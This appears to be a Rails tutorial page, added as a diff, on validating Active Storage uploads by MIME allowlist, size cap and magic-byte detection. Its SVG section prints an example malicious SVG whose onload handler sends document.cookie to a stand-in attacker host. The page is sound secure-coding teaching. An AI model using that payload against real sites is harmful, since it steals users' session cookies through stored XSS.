@@ -1,0 +1,140 @@
+<!DOCTYPE html>
+<html lang="en" data-lang="rails">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Validating uploaded files · Rails Guide | SaKKo</title>
+<!-- seo:start -->
+<meta name="description" content="Accepting arbitrary files from the internet is one of the fastest ways to fill your disk or open an XSS hole. Always validate both content type and file…">
+<meta name="keywords" content="active, storage, validation, content, type, size, byte_size, ruby on rails, rails api">
+<meta name="author" content="Tanasak Tantitarntong (SaKKo)">
+<meta name="robots" content="index, follow, max-image-preview:large, max-snippet:-1">
+<link rel="canonical" href="https://www.sakko.dev/r130-file-validation.html">
+<link rel="alternate" hreflang="en" href="https://www.sakko.dev/r130-file-validation.html">
+<link rel="alternate" hreflang="x-default" href="https://www.sakko.dev/r130-file-validation.html">
+<meta property="og:type" content="article">
+<meta property="og:site_name" content="Developer Field Guide · SaKKo">
+<meta property="og:title" content="Validating uploaded files · Rails Guide | SaKKo">
+<meta property="og:description" content="Accepting arbitrary files from the internet is one of the fastest ways to fill your disk or open an XSS hole. Always validate both content type and file…">
+<meta property="og:url" content="https://www.sakko.dev/r130-file-validation.html">
+<meta property="og:locale" content="en_US">
+<meta property="og:image" content="https://www.sakko.dev/assets/og-card.png">
+<meta property="og:image:width" content="1200">
+<meta property="og:image:height" content="630">
+<meta property="og:image:alt" content="Validating uploaded files · Rails Guide | SaKKo">
+<meta name="twitter:card" content="summary_large_image">
+<meta name="twitter:title" content="Validating uploaded files · Rails Guide | SaKKo">
+<meta name="twitter:description" content="Accepting arbitrary files from the internet is one of the fastest ways to fill your disk or open an XSS hole. Always validate both content type and file…">
+<meta name="twitter:image" content="https://www.sakko.dev/assets/og-card.png">
+<script type="application/ld+json">{"@context":"https://schema.org","@graph":[{"@type":["TechArticle","LearningResource"],"headline":"Validating uploaded files","name":"Validating uploaded files · Rails Guide | SaKKo","description":"Accepting arbitrary files from the internet is one of the fastest ways to fill your disk or open an XSS hole. Always validate both content type and file…","url":"https://www.sakko.dev/r130-file-validation.html","mainEntityOfPage":"https://www.sakko.dev/r130-file-validation.html","inLanguage":"en","image":"https://www.sakko.dev/assets/og-card.png","isAccessibleForFree":true,"author":{"@type":"Person","name":"Tanasak Tantitarntong","alternateName":"SaKKo","url":"https://www.sakko.dev/about.html","sameAs":["https://www.youtube.com/sakkosama","https://www.sakko.dev"]},"publisher":{"@type":"Person","name":"Tanasak Tantitarntong","alternateName":"SaKKo","url":"https://www.sakko.dev/about.html","sameAs":["https://www.youtube.com/sakkosama","https://www.sakko.dev"]},"isPartOf":{"@type":"WebSite","name":"Developer Field Guide · SaKKo","url":"https://www.sakko.dev/"}},{"@type":"BreadcrumbList","itemListElement":[{"@type":"ListItem","position":1,"name":"Home","item":"https://www.sakko.dev/"},{"@type":"ListItem","position":2,"name":"Track #3 · Ruby on Rails API Guide","item":"https://www.sakko.dev/r001-why-rails.html"},{"@type":"ListItem","position":3,"name":"Validating uploaded files","item":"https://www.sakko.dev/r130-file-validation.html"}]}]}</script>
+<!-- seo:end -->
+
+<link rel="icon" href="favicon.ico" sizes="32x32">
+<link rel="icon" href="favicon.svg" type="image/svg+xml">
+<link rel="apple-touch-icon" href="apple-touch-icon.png">
+<link rel="manifest" href="site.webmanifest">
+<meta name="theme-color" content="#f6f5f1">
+<link rel="stylesheet" href="assets/site.css?v=9e0b4112e4">
+<script src="assets/consent.js?v=037bb4728c"></script>
+</head>
+<body data-slug="r130-file-validation">
+<div class="win">
+  <header class="hdr"><div class="titlebar"><span class="dots"><i></i><i></i><i></i></span><span class="t">guest@websec: ~/websec/r130-file-validation — zsh — 100×40</span>
+    <a class="by" href="about.html" title="About the author"><span class="w0">by </span>SaKKo</a>
+    <a class="yt" href="https://www.youtube.com/sakkosama" target="_blank" rel="noopener" title="SaKKo on YouTube"><svg viewBox="0 0 28 20" aria-hidden="true"><rect width="28" height="20" rx="5" fill="#f00"/><path d="M11 5.5v9l8-4.5z" fill="#fff"/></svg><span>YouTube</span></a>
+    <span class="lsw" role="group" aria-label="Language"><a href="r130-file-validation.html" aria-current="true" data-setlang="en">EN</a></span></div>
+  <nav class="top" aria-label="Lessons"><a href="index.html#rails" title="Home">~/</a>
+<a class="trk" href="index.html#security">#1 security</a>
+<a class="trk" href="s01-ubuntu-server-setup.html">#2 server</a>
+<a class="trk on" href="r001-why-rails.html">#3 rails</a>
+<a class="trk" href="t01-touch-typing.html">#4 typing</a>
+<span class="grp">| part 17 · file uploads:</span>
+<a href="r126-activestorage-setup.html" title="Active Storage setup">r126·activestorage-setup</a>
+<a href="r127-upload-image-api.html" title="Upload image API">r127·upload-image-api</a>
+<a href="r128-multipart.html" title="multipart/form-data">r128·multipart-form-data</a>
+<a href="r129-image-variants.html" title="Resizing images with variants">r129·image-variants</a>
+<a href="r130-file-validation.html" aria-current="page" title="Validating uploaded files">r130·file-validation</a>
+<a href="r131-storage-config.html" title="Storage services and config">r131·storage-config</a>
+<a href="index.html#rails" title="All Rails lessons">all lessons ↗</a></nav></header>
+  <main>
+<div class="col">
+<p class="prompt">guest@websec ~ % <b>man r130-file-validation</b></p>
+<h1>Validating uploaded files</h1>
+<p class="lede">Accepting arbitrary files from the internet is one of the fastest ways to fill your disk or open an XSS hole. Always validate both content type and file size on the model.</p>
+<div class="tldr">Allowlist safe MIME types (such as <code>image/png</code>, <code>image/jpeg</code>, <code>image/webp</code>) and cap <code>byte_size</code>. Never trust the client's filename or <code>Content-Type</code> header, and never serve user-uploaded SVGs inline.</div>
+
+<h2 class="h-how">Custom validation on the model</h2>
+<p>Active Storage does not validate file type or size for you. Write a custom validation method on the model so invalid uploads fail with <code>422 Unprocessable Content</code> before anything is saved:</p>
+<div class="code" data-label="ruby · app/models/user.rb"><pre>class User &lt; ApplicationRecord
+  ALLOWED_AVATAR_TYPES = %w[image/jpeg image/png image/webp].freeze
+  MAX_AVATAR_SIZE = 5.megabytes
+
+  has_one_attached :avatar
+
+  validate :acceptable_avatar
+
+  private
+
+  def acceptable_avatar
+    return unless avatar.attached?
+
+    unless avatar.content_type.in?(ALLOWED_AVATAR_TYPES)
+      errors.add(:avatar, "must be a JPEG, PNG, or WebP image")
+    end
+
+    if avatar.byte_size &gt; MAX_AVATAR_SIZE
+      errors.add(:avatar, "must be smaller than 5 MB")
+    end
+  end
+end</pre></div>
+<p>Always guard with <code>return unless avatar.attached?</code> so users without an avatar (or updates that do not touch the avatar) still save cleanly.</p>
+
+<h2 class="h-style">Or use active_storage_validations</h2>
+<p>If several models accept uploads, the <code>active_storage_validations</code> gem replaces that boilerplate with declarative validations:</p>
+<div class="code" data-label="ruby · app/models/user.rb"><pre>class User &lt; ApplicationRecord
+  has_one_attached :avatar
+
+  validates :avatar,
+    content_type: %w[image/jpeg image/png image/webp],
+    size: { less_than: 5.megabytes, message: "must be smaller than 5 MB" }
+end</pre></div>
+
+<h2 class="h-danger">Never trust the client's filename or Content-Type</h2>
+<p>An attacker can rename <code>evil.html</code> to <code>avatar.png</code> and send <code>Content-Type: image/png</code> in a <code>curl</code> request. Checking <code>filename.end_with?(".png")</code> or the raw HTTP header is useless.</p>
+<p>When Active Storage creates a blob, it uses the <b>Marcel</b> gem to inspect the file's <b>magic bytes</b> (the first few bytes of the file that identify its real format — for example, every PNG starts with <code>89 50 4E 47</code>) and sets <code>blob.content_type</code> from that inspection. Checking <code>avatar.content_type</code> against an allowlist therefore checks the detected type, not just the client's claim.</p>
+<p>For a deeper look at file upload attacks, path traversal, and safe download headers, read <a href="10-redirection-and-files.html">Security Lesson 10: Redirection and Files</a>.</p>
+
+<h2 class="h-danger">Why SVG is dangerous for user uploads</h2>
+<p>An SVG looks like an image, but it is actually an XML document that can contain executable JavaScript:</p>
+<div class="code" data-label="html · malicious.svg"><pre><span class="bad">&lt;svg xmlns="http://www.w3.org/2000/svg" onload="fetch('https://attacker.example/?c='+document.cookie)"&gt;
+  &lt;circle r="40" cx="50" cy="50" fill="red"/&gt;
+&lt;/svg&gt;</span></pre></div>
+<p>If a browser opens that SVG inline on your domain, the script runs with your origin's permissions — classic Stored XSS.</p>
+<div class="warn">Do <b>not</b> include <code>image/svg+xml</code> in your user-upload allowlist. Stick to raster formats (<code>image/jpeg</code>, <code>image/png</code>, <code>image/webp</code>). As a second layer of defence, Rails' default <code>config.active_storage.content_types_to_serve_as_binary</code> forces SVGs and HTML files to download as attachments instead of rendering inline — never remove <code>image/svg+xml</code> from that list.</div>
+
+<h2 class="h-fix">Upload safety checklist</h2>
+<div class="sorter"><script type="application/json">{"buckets":[{"id":"safe","label":"Safe practice"},{"id":"risky","label":"Risky — avoid"}],
+ "items":[
+  {"t":"Allowlist image/jpeg, image/png, image/webp and cap byte_size","a":"safe","why":"Restricts uploads to raster images and prevents disk/bandwidth exhaustion."},
+  {"t":"Allow image/svg+xml for user avatars","a":"risky","why":"SVGs can contain JavaScript and cause Stored XSS if rendered inline."},
+  {"t":"Validate by checking filename.end_with?('.png')","a":"risky","why":"Attackers can rename any file to .png; rely on magic-byte detection instead."},
+  {"t":"Keep image/svg+xml in content_types_to_serve_as_binary","a":"safe","why":"Forces browsers to download instead of executing embedded scripts."}
+ ]}</script></div>
+
+<h2 class="h-try" id="check">Check yourself</h2>
+<div class="quiz" data-a="2"><p>Why is checking <code>avatar.filename.to_s.end_with?(".jpg")</code> not enough to validate an upload?</p><div class="opts"><button type="button">Rails strips file extensions before saving</button><button type="button">JPEG files can also end in <code>.png</code></button><button type="button">A client can rename any malicious file to end in <code>.jpg</code></button></div><p class="explain">Filenames and HTTP <code>Content-Type</code> headers are controlled by the client. Active Storage inspects the file's magic bytes with Marcel to determine its real content type.</p></div>
+
+<div class="quiz" data-a="0"><p>Why should user-uploaded avatars exclude <code>image/svg+xml</code>?</p><div class="opts"><button type="button">SVG is XML and can embed JavaScript, creating a Stored XSS risk</button><button type="button">Active Storage cannot store SVG files</button><button type="button">SVG files are always larger than 5 MB</button></div><p class="explain">SVGs can contain <code>&lt;script&gt;</code> tags and event handlers like <code>onload</code>. Stick to raster formats (JPEG, PNG, WebP) for user uploads.</p></div>
+
+<div class="quiz" data-a="1"><p>In a custom Active Storage validation, what happens if you forget <code>return unless avatar.attached?</code>?</p><div class="opts"><button type="button">Rails automatically skips the validation</button><button type="button">Records without an avatar fail validation or raise an error when checking <code>content_type</code>/<code>byte_size</code></button><button type="button">Active Storage attaches a default blank image</button></div><p class="explain">When no file is attached, <code>avatar.content_type</code> and <code>avatar.byte_size</code> are <code>nil</code>, so your checks will fail or raise <code>NoMethodError</code>.</p></div>
+</div>
+
+<div class="col"><label class="readmark"><input type="checkbox" id="read-r130-file-validation"> Mark lesson r130 as read</label><div class="pager"><a href="r129-image-variants.html">◀ r129 Resizing images with variants</a><a href="r131-storage-config.html">r131 Storage services and config ▶</a></div></div>
+  </main>
+  <footer class="site">Based on the <a href="https://guides.rubyonrails.org/">Ruby on Rails Guides</a> (CC BY-SA 4.0), the book “Soon to be Ruby programmer”, and the conventions in our own codebase. Code samples are written for teaching.</footer>
+</div>
+<script src="assets/site.js?v=529a226832"></script>
+
+<script src="assets/widgets.js?v=3fa516c92d"></script>
+</body>
+</html>
